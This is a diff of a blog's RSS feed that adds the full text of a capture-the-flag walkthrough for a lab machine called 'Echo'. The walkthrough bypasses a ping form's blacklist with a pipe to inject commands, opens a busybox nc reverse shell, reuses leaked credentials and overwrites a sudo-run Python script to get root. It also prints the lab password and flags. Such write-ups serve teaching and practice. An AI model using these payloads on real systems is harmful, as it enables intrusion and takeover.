@@ -1,44 +1,152 @@
 <?xml version="1.0" encoding="utf-8" standalone="yes"?>
-<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom">
+<rss version="2.0" xmlns:atom="http://www.w3.org/2005/Atom" xmlns:content="http://purl.org/rss/1.0/modules/content/">
   <channel>
     <title>Blacklist-Bypass on Null Blog</title>
     <link>https://nvru.github.io/tags/blacklist-bypass/</link>
     <description>Recent content in Blacklist-Bypass on Null Blog</description>
-    <generator>Hugo -- gohugo.io</generator>
-    <language>en-US</language>
-    <lastBuildDate>Sat, 31 Oct 2026 00:00:00 +0000</lastBuildDate><atom:link href="https://nvru.github.io/tags/blacklist-bypass/index.xml" rel="self" type="application/rss+xml" />
+    <generator>Hugo</generator>
+    <language>en</language>
+    <lastBuildDate>Sat, 31 Oct 2026 00:00:00 +0000</lastBuildDate>
+    <atom:link href="https://nvru.github.io/tags/blacklist-bypass/index.xml" rel="self" type="application/rss+xml" />
     <item>
       <title>Echo - Walkthrough</title>
       <link>https://nvru.github.io/walkthrough/hmv/echo/</link>
       <pubDate>Sat, 31 Oct 2026 00:00:00 +0000</pubDate>
-      
       <guid>https://nvru.github.io/walkthrough/hmv/echo/</guid>
-      
-      <description>&lt;h2 id=&#34;overview&#34;&gt;Overview&lt;/h2&gt;
-&lt;ul&gt;
-&lt;li&gt;&lt;strong&gt;Attacker IP:&lt;/strong&gt; &lt;code&gt;192.168.122.1&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Target Machine IP:&lt;/strong&gt; &lt;code&gt;192.168.122.51&lt;/code&gt;&lt;/li&gt;
-&lt;li&gt;&lt;strong&gt;Difficulty:&lt;/strong&gt; &lt;code&gt;Easy&lt;/code&gt;&lt;/li&gt;
-&lt;/ul&gt;
-&lt;p&gt;The objective was to enumerate the target, identify exposed services, gain initial access through a command injection vulnerability in a ping utility, and escalate privileges by abusing sudo access to a report utility whose Python script was writable by a non-privileged group.&lt;/p&gt;
-&lt;hr&gt;
-&lt;h2 id=&#34;port-scanning&#34;&gt;Port Scanning&lt;/h2&gt;
-&lt;h3 id=&#34;rustscan&#34;&gt;RustScan&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-bash&#34; data-lang=&#34;bash&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;rustscan -a 192.168.122.51 -- -sV -sC -A -oA nmap/rust-init
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;h3 id=&#34;results&#34;&gt;Results&lt;/h3&gt;
-&lt;div class=&#34;highlight&#34;&gt;&lt;pre tabindex=&#34;0&#34; style=&#34;color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;&#34;&gt;&lt;code class=&#34;language-text&#34; data-lang=&#34;text&#34;&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;PORT   STATE SERVICE REASON  VERSION
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;22/tcp open  ssh     syn-ack OpenSSH 10.2p1 Ubuntu 2ubuntu3.6 (Ubuntu Linux; protocol 2.0)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;80/tcp open  http    syn-ack Apache httpd 2.4.66 ((Ubuntu))
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-robots.txt: 2 disallowed entries
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_/backups/ /config.php
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-title: Echo Diagnostics | Network Appliance
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;| http-methods:
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_  Supported Methods: GET HEAD POST OPTIONS
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;|_http-server-header: Apache/2.4.66 (Ubuntu)
-&lt;/span&gt;&lt;/span&gt;&lt;span style=&#34;display:flex;&#34;&gt;&lt;span&gt;Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
-&lt;/span&gt;&lt;/span&gt;&lt;/code&gt;&lt;/pre&gt;&lt;/div&gt;&lt;p&gt;Only two services were exposed:&lt;/p&gt;</description>
-      
+      <description>Walkthrough for the Echo machine (Easy Linux).</description>
+      <content:encoded><![CDATA[<h2 id="overview">Overview</h2>
+<ul>
+<li><strong>Attacker IP:</strong> <code>192.168.122.1</code></li>
+<li><strong>Target Machine IP:</strong> <code>192.168.122.51</code></li>
+<li><strong>Difficulty:</strong> <code>Easy</code></li>
+</ul>
+<p>The objective was to enumerate the target, identify exposed services, gain initial access through a command injection vulnerability in a ping utility, and escalate privileges by abusing sudo access to a report utility whose Python script was writable by a non-privileged group.</p>
+<hr>
+<h2 id="port-scanning">Port Scanning</h2>
+<h3 id="rustscan">RustScan</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>rustscan -a 192.168.122.51 -- -sV -sC -A -oA nmap/rust-init
+</span></span></code></pre></div><h3 id="results">Results</h3>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>PORT   STATE SERVICE REASON  VERSION
+</span></span><span style="display:flex;"><span>22/tcp open  ssh     syn-ack OpenSSH 10.2p1 Ubuntu 2ubuntu3.6 (Ubuntu Linux; protocol 2.0)
+</span></span><span style="display:flex;"><span>80/tcp open  http    syn-ack Apache httpd 2.4.66 ((Ubuntu))
+</span></span><span style="display:flex;"><span>| http-robots.txt: 2 disallowed entries
+</span></span><span style="display:flex;"><span>|_/backups/ /config.php
+</span></span><span style="display:flex;"><span>|_http-title: Echo Diagnostics | Network Appliance
+</span></span><span style="display:flex;"><span>| http-methods:
+</span></span><span style="display:flex;"><span>|_  Supported Methods: GET HEAD POST OPTIONS
+</span></span><span style="display:flex;"><span>|_http-server-header: Apache/2.4.66 (Ubuntu)
+</span></span><span style="display:flex;"><span>Service Info: OS: Linux; CPE: cpe:/o:linux:linux_kernel
+</span></span></code></pre></div><p>Only two services were exposed:</p>
+<ul>
+<li>SSH on port <strong>22</strong></li>
+<li>Apache HTTP Server on port <strong>80</strong></li>
+</ul>
+<p>The web application became the primary attack surface.</p>
+<hr>
+<h2 id="enumeration">Enumeration</h2>
+<h3 id="http-enumeration">HTTP Enumeration</h3>
+<p>Browsing to the web server loaded <strong>Echo Diagnostics</strong>, a network appliance interface.</p>
+<p>The page disclosed the name of a daemon along with its absolute path, the system administrator name <strong>clara</strong>, and a text box used to ping servers.</p>
+<p><img alt="HTTP page" loading="lazy" src="/images/hmv/echo/http.png"></p>
+<p>To make the virtual host easier to work with, I added it to <code>/etc/hosts</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>echo <span style="color:#e6db74">&#39;192.168.122.51 echo.hmv&#39;</span> | sudo tee -a /etc/hosts
+</span></span></code></pre></div><p>The initial scan had already revealed two disallowed entries in <code>robots.txt</code>:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/backups/
+</span></span><span style="display:flex;"><span>/config.php
+</span></span></code></pre></div><hr>
+<h3 id="backups-directory">Backups Directory</h3>
+<p>Checking <code>/backups/</code> revealed a file named <code>dev_notes.txt</code>.</p>
+<p><img alt="Developer note" loading="lazy" src="/images/hmv/echo/dev_note.png"></p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>Internal Note - DevOps Echo Team
+</span></span><span style="display:flex;"><span>---------------------------------
+</span></span><span style="display:flex;"><span>Hi Clara,
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>Please remember that system administration accounts must not share credentials with web database connections in config.php.
+</span></span><span style="display:flex;"><span>Also, the echo-report utility in /usr/local/bin has been configured with sudo access for the &#39;devs&#39; team so you can test node health summaries without requesting root password.
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>- DevOps Lead
+</span></span></code></pre></div><p>The note leaked two important pieces of information:</p>
+<ul>
+<li>Credentials were stored in <code>config.php</code></li>
+<li>The <code>devs</code> group could run <code>echo-report</code> through sudo</li>
+</ul>
+<hr>
+<h3 id="ping-functionality">Ping Functionality</h3>
+<p>Before attempting injection, I verified that the ping form actually executed commands on the target by monitoring traffic on my machine.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo tcpdump -i virbr0 -v
+</span></span></code></pre></div><p>The target successfully pinged my host from the web interface.</p>
+<p><img alt="Ping test" loading="lazy" src="/images/hmv/echo/tcpdump.png"></p>
+<p><img alt="Ping response" loading="lazy" src="/images/hmv/echo/ping.png"></p>
+<hr>
+<h3 id="command-injection">Command Injection</h3>
+<p>The ping input was passed to a shell command, so I tested for command injection.</p>
+<p>The application used a blacklist that blocked semicolons and backticks.</p>
+<p><img alt="Filtered input" loading="lazy" src="/images/hmv/echo/filter.png"></p>
+<p>However, other shell metacharacters were still accepted, such as the pipe character <code>|</code> and <code>&amp;</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>127.0.0.1 | id
+</span></span></code></pre></div><p>The command executed successfully.</p>
+<p><img alt="Command injection" loading="lazy" src="/images/hmv/echo/command_inject.png"></p>
+<p>The target also had <code>busybox</code> available.</p>
+<p><img alt="Busybox" loading="lazy" src="/images/hmv/echo/which_busybox.png"></p>
+<hr>
+<h2 id="initial-access">Initial Access</h2>
+<p>With command execution confirmed, I used <code>busybox nc</code> to spawn a reverse shell through the vulnerable ping field.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>127.0.0.1 | busybox nc 192.168.122.1 4444 -e /bin/sh
+</span></span></code></pre></div><p>The payload connected back to my listener and provided a shell as <strong>www-data</strong>.</p>
+<p><img alt="Reverse shell" loading="lazy" src="/images/hmv/echo/rev.png"></p>
+<hr>
+<h2 id="privilege-escalation">Privilege Escalation</h2>
+<h3 id="www-data--clara">www-data → clara</h3>
+<p>The <code>config.php</code> file referenced in the developer note contained credentials for Clara&rsquo;s database account.</p>
+<p><img alt="config.php" loading="lazy" src="/images/hmv/echo/config_php.png"></p>
+<p>No database service was running, so the credentials could not be used for their intended purpose. I tested them against the system account instead.</p>
+<p>The credentials worked.</p>
+<p><img alt="su clara" loading="lazy" src="/images/hmv/echo/su_clara.png"></p>
+<hr>
+<h3 id="enumerating-clara">Enumerating Clara</h3>
+<p>Clara was a member of the <strong>devs</strong> group, matching the information from the developer note.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>groups
+</span></span></code></pre></div><p><img alt="Clara groups" loading="lazy" src="/images/hmv/echo/clara_groups.png"></p>
+<p>Checking the local accounts showed only the default Ubuntu user, <code>clara</code>, and <code>root</code>.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>cat /etc/passwd | grep sh$
+</span></span></code></pre></div><p><img alt="Users" loading="lazy" src="/images/hmv/echo/users.png"></p>
+<p><code>doas</code> was not available on the machine.</p>
+<p>From the reverse shell, sudo did not show the expected permissions. The reason was group membership: the new group was only applied in a fresh login session. After connecting over SSH as Clara, the sudo rule was visible.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>ssh clara@echo.hmv
+</span></span><span style="display:flex;"><span>sudo -l
+</span></span></code></pre></div><p><img alt="sudo permissions" loading="lazy" src="/images/hmv/echo/sudo_clara.png"></p>
+<p>Clara could run the following binary as root without a password:</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>/usr/local/bin/echo-report
+</span></span></code></pre></div><hr>
+<h3 id="devs-group--root">devs group → root</h3>
+<p>Since Clara belonged to <code>devs</code>, I searched for files associated with that group.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>find / -group devs 2&gt;/dev/null
+</span></span></code></pre></div><p>The search revealed <code>/opt/echo</code>, a directory that Clara could write to.</p>
+<p><img alt="devs group files" loading="lazy" src="/images/hmv/echo/find_dev_group_files.png"></p>
+<p>Inspecting the report utility showed that it executed a Python script.</p>
+<p><img alt="echo-report" loading="lazy" src="/images/hmv/echo/echo_reporter.png"></p>
+<p>The script contained the <code>run_report()</code> function.</p>
+<p><img alt="reporter.py" loading="lazy" src="/images/hmv/echo/reposter_py.png"></p>
+<p>Because the script was writable by the <code>devs</code> group, I replaced its contents with a payload that spawned a shell.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-python" data-lang="python"><span style="display:flex;"><span><span style="color:#f92672">import</span> os
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span><span style="color:#66d9ef">def</span> <span style="color:#a6e22e">run_report</span>():
+</span></span><span style="display:flex;"><span>    os<span style="color:#f92672">.</span>execl(<span style="color:#e6db74">&#34;/bin/sh&#34;</span>, <span style="color:#e6db74">&#34;sh&#34;</span>)
+</span></span></code></pre></div><p><img alt="Modified script" loading="lazy" src="/images/hmv/echo/new_reposter.png"></p>
+<p>Running the report utility through sudo executed the modified script as root.</p>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-bash" data-lang="bash"><span style="display:flex;"><span>sudo /usr/local/bin/echo-report
+</span></span></code></pre></div><p><img alt="Root shell" loading="lazy" src="/images/hmv/echo/sudo_echo_reporter.png"></p>
+<p>Root access was obtained.</p>
+<hr>
+<h2 id="credentials">Credentials</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>SSH:
+</span></span><span style="display:flex;"><span>    clara:EchoSummer2026!
+</span></span></code></pre></div><hr>
+<h2 id="flags">Flags</h2>
+<div class="highlight"><pre tabindex="0" style="color:#f8f8f2;background-color:#272822;-moz-tab-size:4;-o-tab-size:4;tab-size:4;-webkit-text-size-adjust:none;"><code class="language-text" data-lang="text"><span style="display:flex;"><span>user:HMV{7e3a91c4b2d840f6a1e582c39d04b6a8}
+</span></span><span style="display:flex;"><span>
+</span></span><span style="display:flex;"><span>root:HMV{5c1b82e9f403d7a86b2914c03e87d19f}
+</span></span></code></pre></div>]]></content:encoded>
     </item>
-    
   </channel>
 </rss>
